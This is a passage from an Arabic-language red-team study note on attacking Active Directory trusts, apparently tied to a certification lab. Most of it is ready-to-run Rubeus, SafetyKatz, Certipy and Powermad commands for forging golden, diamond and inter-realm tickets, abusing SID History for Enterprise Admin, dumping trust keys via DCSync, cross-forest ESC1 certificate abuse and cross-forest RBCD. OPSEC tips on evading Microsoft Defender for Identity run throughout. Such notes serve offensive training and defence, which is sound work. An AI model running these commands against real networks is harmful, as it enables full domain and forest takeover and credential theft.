+Rubeus.exe asktgs /service:http/mcorp-dc.MONEYCORP.LOCAL /dc:mcorp-dc.MONEYCORP.LOCAL /ptt /ticket:&lt;FORGED TICKET&gt;
+winrs -r:mcorp-dc.moneycorp.local cmd</code></pre></div>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الـ option</th>
+<th>معناه</th>
+</tr>
+</thead><tbody><tr>
+<td><code>silver</code></td>
+<td>بنزوّر &quot;TGS&quot; للخدمة <code>krbtgt/&lt;الدومين التاني&gt;</code> = الـ referral TGT</td>
+</tr>
+<tr>
+<td><code>/rc4</code> أو <code>/aes256</code></td>
+<td>الـ hash / المفتاح بتاع الـ <strong>trust</strong></td>
+</tr>
+<tr>
+<td><code>/sid</code></td>
+<td>SID الدومين <strong>الحالي</strong> (الـ child)</td>
+</tr>
+<tr>
+<td><code>/sids</code></td>
+<td>SID جروب <strong>Enterprise Admins</strong> في الـ parent (<code>&lt;parent SID&gt;-519</code>)</td>
+</tr>
+<tr>
+<td><code>/ldap</code></td>
+<td>يجيب بيانات الـ PAC من DC الدومين الحالي (عشان التذكرة تبان حقيقية)</td>
+</tr>
+<tr>
+<td><code>/user</code></td>
+<td>اليوزر اللي بنعمل التذكرة باسمه</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Trusts-Cross-Forest-s15">2.2 krbtgt الـ Child (الأسهل) <a class="anchor" href="#AD-Trusts-Cross-Forest-s15" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">Golden ticket + SID History لـ Enterprise Admins</bdi></span>
+Rubeus.exe golden /user:Administrator /id:500 /domain:us.techcorp.local /sid:&lt;child SID&gt; /groups:513 /sids:&lt;root SID&gt;-519 /aes256:&lt;child krbtgt AES&gt; /ptt
+SafetyKatz.exe &quot;kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:&lt;child SID&gt; /sids:&lt;root SID&gt;-519 /krbtgt:&lt;child krbtgt NTLM&gt; /ptt&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>أهدى (OPSEC) — انتحل هوية الـ DC نفسه‏:‏</strong></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اليوزر = حساب الـ DC، والـ SIDs = Domain Controllers (516) في الـ root + Enterprise Domain Controllers (S-1-5-9)</bdi></span>
+Rubeus.exe golden /user:dcorp-dc$ /id:1000 /domain:dollarcorp.moneycorp.local /sid:&lt;child SID&gt; /groups:513 /sids:&lt;root SID&gt;-516,S-1-5-9 /aes256:&lt;child krbtgt AES&gt; /dc:DCORP-DC.dollarcorp.moneycorp.local /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:mcorp\krbtgt /domain:moneycorp.local&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="rtl">أو Diamond ticket بنفس الـ SIDs (أهدى حاجة – تذكرة حقيقية متعدّلة)</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;child krbtgt AES&gt; /tgtdeleg /enctype:aes /ticketuser:dcorp-dc$ /ticketuserid:1000 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /sids:&lt;root SID&gt;-516,S-1-5-9 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt</code></pre></div>
+<p class="k k-note"><strong>ليه أهدى؟</strong> حساب DC بيعمل <strong>replication</strong> مع الـ root DC ده شيء <strong>طبيعي جدًا</strong> ‏←‏ الـ DCSync من &quot;DC&quot; مش شاذ‏.‏ أما Administrator من الـ child بيعمل DCSync على الـ root = alert واضح‏.‏ والـ Diamond بيتجنّب كمان شكل التذكرة المزوّرة على الـ child DC والـ root DC‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> تذكرة فيها SID History لـ <strong>519</strong> من child domain = MDI بيكشفها (&quot;Suspicious SID History&quot;)‏.‏ نسخة الـ <strong>DC identity (516 + S-1-5-9)</strong> و الـ <strong>Diamond</strong> أهدى بكتير‏.‏</p>
+<h3 id="AD-Trusts-Cross-Forest-s16">2.3 من غير trust key ولا krbtgt‏:‏ Unconstrained Delegation <a class="anchor" href="#AD-Trusts-Cross-Forest-s16" aria-label="لينك القسم ده">#</a></h3>
+<p>لو عندك سيرفر <strong>Unconstrained Delegation</strong> في الـ child‏،‏ تقدر تجبر <strong>الـ root DC</strong> يعمل authentication عليه (Printer Bug) وتاخد الـ TGT بتاعه ‏←‏ DCSync على الـ root‏.‏ التفاصيل في نوتة <strong>AD-Kerberos-Delegation</strong>‏.‏</p>
+<h2 id="AD-Trusts-Cross-Forest-s17"><span class="num">3‏.‏</span> External Trusts و Forest Trusts‏:‏ SID Filtering <a class="anchor" href="#AD-Trusts-Cross-Forest-s17" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s18">3.1 الـ Trust Key عبر الـ External Trust <a class="anchor" href="#AD-Trusts-Cross-Forest-s18" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;        <span class="c"> # <bdi dir="rtl">على الـ DC اللي عليه الـ external trust</bdi></span>
+Rubeus.exe silver /service:krbtgt/&lt;CURRENT or TARGET realm&gt; /rc4:&lt;trust key&gt; /sid:&lt;current domain SID&gt; /ldap /user:Administrator /nowrap
+Rubeus.exe asktgs /service:cifs/eurocorp-dc.eurocorp.LOCAL /dc:eurocorp-dc.eurocorp.LOCAL /ptt /ticket:&lt;FORGED TICKET&gt;
+dir \\eurocorp-dc.eurocorp.local\SharedwithDCorp\</code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s19">3.2 SID Filtering والثغرة (RID &gt; 1000) <a class="anchor" href="#AD-Trusts-Cross-Forest-s19" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ <strong>SID Filtering</strong> بيشيل الـ SIDs <strong>عالية الصلاحية</strong> من الـ SID History في أي TGT بيعدّي <strong>حدود الـ forest</strong> ‏←‏ مينفعش تبقى Enterprise Admin في الـ forest التانية بالحيلة اللي فوق‏.‏</p>
+<p class="k k-warn"><strong>الثغرة (من جدول MS-PAC)‏:‏</strong> الـ SIDs اللي شكلها <code>S-1-5-21-&lt;Domain&gt;-R</code> و <strong>R ≥ 1000</strong> (يوزرز وجروبات معمولة يدوي) <strong>مش بتتفلتر</strong> على الـ domain والـ <strong>external</strong> trust boundaries‏.‏ يعني لو الـ trust <strong>external</strong> أو <strong>forest trust ومعاه SID History مفعّل</strong> (<code>/enablesidhistory:yes</code> — بيظهر كـ <strong><code>SIDFilteringForestAware = True</code></strong>)‏،‏ تقدر تحقن SID لـ <strong>جروب RID &gt; 1000</strong> في الـ forest التانية وتاخد صلاحياته‏.‏</p>
+<figure><img src="images/diag-trust-sid-filtering.png" alt="SID Filtering – إيه اللي بيعدّي" width="1500" height="703" loading="lazy" decoding="async"><figcaption>الـ ExtraSids اللي في التذكرة بتعدّي ولا لأ حسب نوع الـ trust‏:‏ <strong>جوه الـ forest</strong> مفيش filtering (إلا لو Quarantined) ‏←‏ <strong>Forest trust افتراضي</strong> صارم ‏←‏ <strong>Forest trust + SID History</strong> (<code>SIDFilteringForestAware</code>) جروبات <strong>RID ≥ 1000</strong> بتعدّي ‏←‏ <strong>PAM trust</strong> حتى الـ EA بيعدّي ‏←‏ <strong>External</strong> الـ SIDs العالية بتتشال‏.‏</figcaption></figure>
+<div class="table" tabindex="0"><table><thead><tr>
+<th><code>IntraForest</code></th>
+<th><code>SIDFilteringForestAware</code></th>
+<th><code>SIDFilteringQuarantined</code></th>
+<th>يعني إيه</th>
+<th>الهجوم</th>
+</tr>
+</thead><tbody><tr>
+<td>True</td>
+<td>—</td>
+<td>False</td>
+<td>جوه الـ forest‏،‏ مفيش filtering</td>
+<td><code>/sids:&lt;root&gt;-519</code> ‏←‏ <strong>EA</strong> (قسم 2)</td>
+</tr>
+<tr>
+<td>True</td>
+<td>—</td>
+<td>True</td>
+<td>quarantine يدوي (نادر)</td>
+<td>الـ SIDs الغريبة بتتشال</td>
+</tr>
+<tr>
+<td>False</td>
+<td>False</td>
+<td>False</td>
+<td>forest trust افتراضي</td>
+<td>وصول كـ نفسك بس + ACLs / FSPs</td>
+</tr>
+<tr>
+<td>False</td>
+<td>True</td>
+<td>False</td>
+<td>forest trust + <code>/enablesidhistory:yes</code></td>
+<td>جروب <strong>RID ≥ 1000</strong> في <code>/sids</code> (EUAdmins 1106)</td>
+</tr>
+<tr>
+<td>False</td>
+<td>True + <code>PIM_TRUST</code></td>
+<td>False</td>
+<td>PAM trust</td>
+<td>Shadow Principal ‏←‏ <strong>EA</strong> في الـ production (قسم 6)</td>
+</tr>
+<tr>
+<td>False</td>
+<td>False</td>
+<td>True</td>
+<td>external trust (quarantine)</td>
+<td>وصول كـ نفسك بس</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADTrust -Filter *                                    <span class="c"> # <bdi dir="rtl">SIDFilteringForestAware = True <i>←</i> SID History مفعّل</bdi></span>
+Get-ADGroup -Filter 'SID -ge &quot;S-1-5-21-&lt;target domain&gt;-1000&quot;' -Server euvendor.local  <span class="c"> # <bdi dir="rtl">جروبات RID &gt;= 1000</bdi></span>
+
+Rubeus.exe silver /user:Administrator /ldap /service:krbtgt/eu.local /aes256:&lt;trust key&gt; /sids:&lt;euvendor SID&gt;-1106 /nowrap  <span class="c"> # <bdi dir="ltr">1106 = EUAdmins</bdi></span>
+Rubeus.exe asktgs /service:host/euvendor-net.euvendor.local /dc:euvendor-dc.euvendor.local /ptt /ticket:&lt;ticket&gt;
+winrs -r:euvendor-net.euvendor.local cmd</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> referral TGT مزوّر شكله طبيعي للـ DC التاني‏.‏ MDI ممكن يكشف SID History غريب‏.‏</p>
+<h3 id="AD-Trusts-Cross-Forest-s20">3.3 الـ AD CS عبر الـ Forest <a class="anchor" href="#AD-Trusts-Cross-Forest-s20" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> AD CS ممكن يتظبط لـ <strong>cross-forest enrollment</strong>‏:‏ forest واحدة فيها الـ PKI (resource forest) والـ forests التانية (account forests) بتثق في الـ CA بتاعها‏.‏ بيتعمل في الدمج بين الشركات‏،‏ أو PKI مركزي لأكتر من forest‏،‏ أو وصول vendors وشركاء‏.‏ خطوات الإعداد‏:‏</p>
+<ul>
+<li>resource forest + <strong>bidirectional trust</strong> مع الـ account forests‏.‏</li>
+<li>تفعيل <strong>LDAP referral</strong> على الـ enterprise CAs‏.‏</li>
+<li>إضافة حساب جهاز الـ CA لجروب <strong>Cert Publishers</strong> في كل account forest‏.‏</li>
+<li>نشر الـ root CA certificate في الـ account forests‏.‏</li>
+<li>مزامنة الـ templates وباقي الـ PKI objects بـ <strong>PKISync</strong>‏.‏</li>
+</ul>
+<p class="k k-target"><strong>الاستغلال‏:‏</strong> لو الـ CA بتاع الـ forest بتاعتك <strong>متوثّق فيه</strong> في forest تانية‏،‏ و فيه template ضعيف (ESC1 = <strong>EnrolleeSuppliesSubject</strong>) إنت تقدر تعمل enroll فيه ‏←‏ تطلب شهادة بـ UPN <strong>أدمن الـ forest التانية</strong> ‏←‏ PKINIT هناك ‏←‏ <strong>EA في الـ forest التانية</strong>‏.‏</p>
+<figure><img src="images/diag-crossforest-adcs.png" alt="Cross-Forest AD CS" width="1500" height="696" loading="lazy" decoding="async"><figcaption>(1) الـ CA بتاعنا (<code>TECHCORP-DC-CA</code>) منشور في <code>Enrollment Services</code> بتاعة <code>usvendor</code> ‏←‏ (2) SID الـ Administrator هناك ‏←‏ (3-4) شهادة من template ضعيف بـ UPN <code>administrator@usvendor.local</code> ‏←‏ (5-6) PKINIT على <code>usvendor-dc</code> ‏←‏ TGT + NT hash‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) الـ CAs اللي usvendor.local بتثق فيها</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=usvendor,DC=local&quot; -Filter * -Server usvendor.local</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">2) SID الـ Administrator في الـ forest التانية (بتذكرة pawadmin – ccache)</bdi></span>
+export KRB5CCNAME=/mnt/c/AD/Tools/pawadmin@US.TECHCORP.LOCAL.ccache
+certipy account -k -u pawadmin@us.techcorp.local -user administrator -target usvendor-dc.usvendor.local read
+<span class="c"># <bdi dir="rtl">3) شهادة بـ UPN أدمن usvendor من template ضعيف على الـ CA بتاعنا (+ الـ SID للـ strong mapping)</bdi></span>
+certipy req -k -u pawadmin@us.techcorp.local -ca TECHCORP-DC-CA -target techcorp-dc.techcorp.local -template &lt;WEAK_TEMPLATE&gt; -upn administrator@usvendor.local -sid &lt;usvendor Administrator SID&gt;
+<span class="c"># <bdi dir="rtl">4) PKINIT على DC الـ forest التانية <i>←</i> TGT + NT hash</bdi></span>
+certipy auth -pfx administrator.pfx -dc-ip &lt;usvendor-dc IP&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>pawadmin</code> عنده <strong>enrollment rights</strong> على الـ template‏،‏ والـ template عليه <strong>EnrolleeSuppliesSubject</strong> ‏←‏ تقدر تكتب أي UPN (ESC1)‏.‏</li>
+<li><code>-sid</code> بيحط الـ SID في الشهادة عشان الـ <strong>strong certificate mapping</strong> (KB5014754) على DCs متحدّثة‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> طلب الشهادة بيتسجّل على الـ CA (Event 4886/4887) والـ UPN فيه مختلف عن الطالب‏،‏ ده واضح لأي حد بيراجع الـ issued certificates‏.‏ PKINIT = 4768 بـ pre-auth type 16‏.‏</p>
+<h2 id="AD-Trusts-Cross-Forest-s21"><span class="num">4‏.‏</span> Cross-Forest RBCD <a class="anchor" href="#AD-Trusts-Cross-Forest-s21" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Kevin-Robertson/Powermad"><svg aria-hidden="true"><use href="#i-git"/></svg>Kevin-Robertson/Powermad</a>
+<a class="tool" dir="ltr" href="https://github.com/MichaelGrafnetter/DSInternals"><svg aria-hidden="true"><use href="#i-git"/></svg>MichaelGrafnetter/DSInternals</a></p>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> RBCD بيشتغل عبر الـ forest trust‏.‏ وأحلى حاجة‏:‏ <strong>حساب الـ trust</strong> (<code>EU$</code> مثلًا) بيتعامل في الـ forest التانية كـ <strong>Domain User</strong> ‏←‏ يقدر يضيف لحد <strong>10 أجهزة</strong> (MachineAccountQuota)‏.‏</p>
+<figure><img src="images/diag-cross-forest-rbcd.png" alt="Cross-Forest RBCD" width="1500" height="695" loading="lazy" decoding="async"><figcaption>(1) ACEs في <code>eu.local</code> بالـ SID بتاعك ‏←‏ <code>fileadmin</code> عنده Write على <code>eu-file</code> ‏←‏ (2) DCSync لحساب الـ trust <code>eu$</code> ‏←‏ (3) TGT بيه (Domain User في <code>eu.local</code>) ‏←‏ جهاز جديد بالـ MAQ ‏←‏ (4) RBCD على <code>eu-file</code> ‏←‏ (5-7) S4U على <code>eu-dc</code> ‏←‏ administrator على <code>eu-file</code>‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) دوّر على ACLs ليك في الـ forest التانية بالـ SID (الاسم مش هيتحل عبر الـ trust)</bdi></span>
+Get-DomainObjectAcl -Domain eu.local -ResolveGUIDs | ?{$_.SecurityIdentifier -match '&lt;your user SID&gt;'}
+
+<span class="c"># <bdi dir="rtl">2) مفاتيح حساب الـ trust (DCSync من الدومين بتاعك)</bdi></span>
+Get-ADReplAccount -SamAccountName eu$ -Server us-dc
+
+<span class="c"># <bdi dir="rtl">3) بيه، اعمل جهاز جديد في eu.local (Powermad – بنفس طريقة تسمية أجهزتهم)</bdi></span>
+Rubeus.exe asktgt /user:eu$ /aes256:&lt;eu$ AES256&gt; /domain:eu.local /opsec /ptt       <span class="c"> # <bdi dir="rtl">TGT لحساب الـ trust = Domain User في eu.local</bdi></span>
+. C:\AD\Tools\Powermad\Powermad.ps1
+New-MachineAccount -Domain eu.local -MachineAccount eu-wkstnX -Password $(ConvertTo-SecureString '&lt;machine password&gt;' -AsPlainText -Force) -Verbose
+
+<span class="c"># <bdi dir="rtl">4) ظبّط RBCD على الهدف للجهاز الجديد (من session بتذكرة fileadmin اللي عنده Write على eu-file)</bdi></span>
+Set-ADComputer -Identity eu-file -Server eu.local -PrincipalsAllowedToDelegateToAccount 'eu-wkstnX$'
+
+<span class="c"># <bdi dir="rtl">5) مفتاح الجهاز الجديد <i>←</i> TGT ليه</bdi></span>
+Rubeus.exe hash /user:eu-wkstnX$ /password:&lt;machine password&gt; /domain:eu.local
+Rubeus.exe asktgt /user:eu-wkstnX$ /aes256:&lt;eu-wkstnX$ AES256&gt; /domain:eu.local /opsec /force /outfile:C:\AD\Tools\eu-wkstnX.kirbi
+
+<span class="c"># <bdi dir="rtl">6) S4U عبر الـ forest <i>←</i> ادخل</bdi></span>
+Rubeus.exe s4u /user:eu-wkstnX$ /domain:eu.local /msdsspn:cifs/eu-file.eu.local /impersonateuser:administrator /altservice:http,host,cifs /dc:eu-dc.eu.local /ptt /ticket:C:\AD\Tools\eu-wkstnX.kirbi
+klist
+winrs -r:eu-file.eu.local cmd</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>asktgt /user:eu$</code>‏:‏ الـ AES key بتاع حساب الـ trust جه من <code>Get-ADReplAccount</code> (خطوة 2) ‏←‏ تذكرة كـ Domain User في eu.local‏.‏</li>
+<li><code>Rubeus hash</code>‏:‏ بيحوّل باسورد الجهاز اللي إنت اخترته لـ AES256 عشان الـ <code>asktgt</code> يبقى بـ AES (أهدى من RC4)‏.‏</li>
+<li><code>/altservice:http,host,cifs</code>‏:‏ من نفس التذكرة تاخد CIFS (ملفات) و HTTP (WinRM) و HOST‏.‏</li>
+<li class="k k-tip"><strong>مثال للتسمية‏:‏</strong> trust بين <code>Test.local ⇄ Corp.local</code> ‏←‏ في <code>Test.local</code> هتلاقي حساب <strong><code>CORP$</code></strong> وفي <code>Corp.local</code> حساب <strong><code>TEST$</code></strong>‏.‏ حساب <code>TEST$</code> ده جوه Corp.local = يوزر عادي يقدر يضيف 10 أجهزة‏.‏</li>
+</ul>
+<p class="k k-note"><strong>ليه جهاز جديد بدل جهازنا؟</strong> الكورس بيقول إن Rubeus <strong>بيفشل في الـ s4u عبر الـ forests</strong> لو استخدمت جهاز من الـ forest بتاعك ‏←‏ لازم الجهاز يكون <strong>في الـ forest المستهدفة</strong>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> إنشاء computer account (Powermad) <strong>مش OPSEC safe</strong> (Event 4741) — الكورس نفسه بيقول كده‏.‏</p>
+<h2 id="AD-Trusts-Cross-Forest-s22"><span class="num">5‏.‏</span> Foreign Security Principals (FSPs) و ACLs عبر الـ Forest <a class="anchor" href="#AD-Trusts-Cross-Forest-s22" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong></p>
+<ul>
+<li><strong>FSP</strong> = بيمثّل principal من <strong>forest تانية</strong> (أو identities خاصة زي Authenticated Users)‏.‏ بيتخزّن <strong>الـ SID بس</strong> في container الـ <strong>ForeignSecurityPrincipals</strong> ويتحل عن طريق الـ trust‏.‏</li>
+<li>الـ FSPs بتسمح تضيف principals من برّه لـ <strong>Domain Local groups</strong> ‏←‏ يوصلوا لـ resources‏.‏</li>
+<li>كتير بتتنسي أو بتتظبط غلط أو صعب تتنضف ‏←‏ <strong>فرصة</strong>‏.‏</li>
+<li><strong>ACLs‏:‏</strong> ممكن principal من forest تانية ياخد صلاحيات <strong>مباشرة في ACL</strong> ‏←‏ ده <strong>مش بيظهر</strong> في container الـ FSP (اللي بيتملي بس لما يتضاف لجروب)‏.‏</li>
+</ul>
+<h3 id="AD-Trusts-Cross-Forest-s23">5.0 خلفية لازمة‏:‏ أنواع ونطاقات الجروبات (Groups) <a class="anchor" href="#AD-Trusts-Cross-Forest-s23" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الجروب</strong> object بيجمع users وcomputers وجروبات تانية عشان تدّيهم صلاحيات أو تعمل delegation لمهام إدارية أو قوائم إيميل‏.‏ فيه <strong>نوعين</strong>‏:‏</p>
+<ul>
+<li><strong>Security group‏:‏</strong> بيدّي صلاحيات (security principal‏،‏ بيتحط في الـ DACL)‏.‏ ده اللي يهمنا في الهجوم‏.‏</li>
+<li><strong>Distribution group‏:‏</strong> قوائم إيميل (Exchange / Outlook) بس‏،‏ <strong>مينفعش</strong> يدّي صلاحيات‏.‏</li>
+</ul>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>النطاق (Scope)</th>
+<th>الأعضاء منين</th>
+<th>يتستخدم في صلاحيات فين</th>
+<th>الفكرة</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Global</strong></td>
+<td>دومينه <strong>بس</strong></td>
+<td>أي دومين في الـ forest أو trusted</td>
+<td><strong>&quot;مين&quot;</strong> اليوزر (قسم / دور)‏:‏ <code>Finance_Users</code></td>
+</tr>
+<tr>
+<td><strong>Domain Local</strong></td>
+<td><strong>أي دومين</strong> + <strong>forests متوثّق فيها</strong> (كـ FSP)</td>
+<td>دومينه بس</td>
+<td><strong>&quot;يوصل لإيه&quot;</strong> (resource)‏:‏ <code>FileServer_Finance_Read</code></td>
+</tr>
+<tr>
+<td><strong>Universal</strong></td>
+<td>أي دومين في <strong>نفس الـ forest</strong></td>
+<td>أي دومين في الـ forest</td>
+<td>يجمع Global groups من دومينات مختلفة (متخزّن في الـ GC)</td>
+</tr>
+</tbody></table></div>
+<figure><img src="images/diag-agdlp.png" alt="AGDLP / AGUDLP" width="1500" height="335" loading="lazy" decoding="async"><figcaption>نموذج <strong>AGDLP</strong>‏:‏ <strong>A</strong>ccount ‏←‏ <strong>G</strong>lobal (مين) ‏←‏ <strong>D</strong>omain <strong>L</strong>ocal (يوصل لإيه) ‏←‏ <strong>P</strong>ermission‏.‏ وفي أكتر من دومين <strong>AGUDLP</strong>‏:‏ Global من كل دومين ‏←‏ <strong>U</strong>niversal ‏←‏ Domain Local‏.‏ 🎯 للمهاجم‏:‏ الـ principal من <strong>forest تانية</strong> مينفعش يدخل غير <strong>Domain Local</strong> (ومنها Builtin زي <code>Administrators</code>) ‏←‏ دوّر هناك‏.‏</figcaption></figure>
+<figure><img src="images/group-scope-conversion.png" alt="تحويل الـ scope" width="1266" height="839" loading="lazy" decoding="async"><figcaption>تحويل الـ scope‏:‏ <strong>Global ‏←‏ Universal</strong> لو مش عضو في Global تاني‏،‏ <strong>Universal ‏←‏ Global</strong> لو مافيهوش Universal أعضاء‏،‏ <strong>Domain Local ‏←‏ Universal</strong> لو مافيهوش Domain Local أعضاء‏،‏ <strong>Universal ‏←‏ Domain Local</strong> مسموح دايمًا‏،‏ و <strong>Global ↔ Domain Local</strong> مباشرة ممنوع (عدّي على Universal)‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADGroup -Filter * -Properties GroupScope,GroupCategory | select Name,GroupScope,GroupCategory         <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+Get-DomainGroup -Properties samaccountname,grouptype                                                      <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+Get-ADGroup -Filter {GroupScope -eq &quot;DomainLocal&quot;} | select Name                                       <span class="c"> # <bdi dir="rtl">فين الـ FSPs ممكن تكون</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s24">5.1 الـ FSPs والـ ACLs الخارجية <a class="anchor" href="#AD-Trusts-Cross-Forest-s24" aria-label="لينك القسم ده">#</a></h3>
+<figure><img src="images/diag-fsp.png" alt="Foreign Security Principals" width="1500" height="500" loading="lazy" decoding="async"><figcaption>principal من forest تانية بيوصل بطريقتين‏:‏ <strong>عضوية في Domain Local group</strong> (بيتعمل له FSP object في <code>CN=ForeignSecurityPrincipals</code>) أو <strong>ACE مباشر في ACL</strong> (من غير FSP object ‏←‏ لازم تدوّر بالـ SID)‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">FSPs</bdi></span>
+Find-ForeignGroup -Verbose                     <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+Find-ForeignUser -Verbose
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;}    <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+
+<span class="c"># <bdi dir="rtl">ACLs لـ principals من برّه</bdi></span>
+Find-InterestingDomainAcl -Domain dbvendor.local</code></pre></div>
+<h4 id="AD-Trusts-Cross-Forest-s25">Enumeration الـ FSPs بالتفصيل <a class="anchor" href="#AD-Trusts-Cross-Forest-s25" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) الـ trust واتجاهه (من db.local)</bdi></span>
+Get-ADTrust -Filter * | select Source,Target,TGTDelegation,TrustAttributes,Direction,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined
+<span class="c"># <bdi dir="rtl">2) SID الدومين التاني (عشان تعرف الـ FSPs بتوعه)</bdi></span>
+Get-ADDomain -Server dbvendor.local | select DomainSID
+<span class="c"># <bdi dir="rtl">3) كل الـ FSPs في db.local</bdi></span>
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;} | select -Expand DistinguishedName
+<span class="c"># <bdi dir="rtl">4) مين صاحب الـ SID ده في dbvendor؟</bdi></span>
+Get-ADUser -Server dbvendor.local -Identity S-1-5-21-&lt;dbvendor&gt;-5104
+<span class="c"># <bdi dir="rtl">5) الـ FSP ده عضو في أنهي جروبات عندنا؟</bdi></span>
+$fsp = 'CN=S-1-5-21-&lt;dbvendor&gt;-5104,CN=ForeignSecurityPrincipals,DC=db,DC=local'
+Get-ADGroup -LDAPFilter &quot;(member=$fsp)&quot; | select Name,DistinguishedName,GroupScope,GroupCategory
+<span class="c"># <bdi dir="rtl">PowerView: كل الجروبات اللي فيها أعضاء من برّه</bdi></span>
+Find-ForeignGroup -Verbose</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ FSPs لازم تتراجع وتتشال لو مش محتاجينها‏،‏ لأنها ممكن تكون عالية الصلاحية جدًا ومحدش واخد باله منها (حسابات من forest تانية ليها حقوق في الـ forest بتاعتك)‏.‏</p>
+<h2 id="AD-Trusts-Cross-Forest-s26"><span class="num">6‏.‏</span> PAM Trust (Bastion / Red Forest) <a class="anchor" href="#AD-Trusts-Cross-Forest-s26" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ <strong>PAM trust</strong> بيتعمل بين <strong>Bastion forest</strong> (Red Forest) و الـ <strong>Production forest</strong> اللي بيديرها‏.‏ بيسمح بإدارة الـ production <strong>بصلاحيات عالية من غير credentials الـ production</strong> — عن طريق <strong>Shadow Principals</strong> في الـ bastion <strong>متربطة بـ SIDs جروبات DA / EA في الـ production</strong>‏.‏ لو اخترقت الـ bastion أو عضو في Shadow Principal ‏←‏ <strong>الـ production كلها</strong>‏.‏</p>
+<figure><img src="images/diag-pam-trust.png" alt="PAM Trust – Shadow Principals" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) trust بـ <code>ForestTransitive</code> ومن غير <code>SIDFilteringQuarantined</code> = PAM ‏←‏ (2) <code>msDS-ShadowPrincipalSid</code> = SID الـ Enterprise Admins في الـ production ‏←‏ (3) عضو في الـ shadow principal ‏←‏ (4-5) <code>Enter-PSSession</code> على <code>production-dc</code> = <strong>EA في الـ production</strong>‏.‏</figcaption></figure>
+<p class="k k-note"><strong>الصورة الكاملة (Microsoft + labofapenetrationtester)‏:‏</strong></p>
+<ul>
+<li>عندك <strong>Production / User forests</strong> عادية‏،‏ و <strong>Bastion (Red / Administration) forest</strong> معزولة فيها الأدمنز والـ assets الحساسة‏.‏ <strong>PAM</strong> اتقدّم في <strong>Server 2016</strong> عشان يقلّل سرقة الـ credentials (PtH و phishing)‏.‏</li>
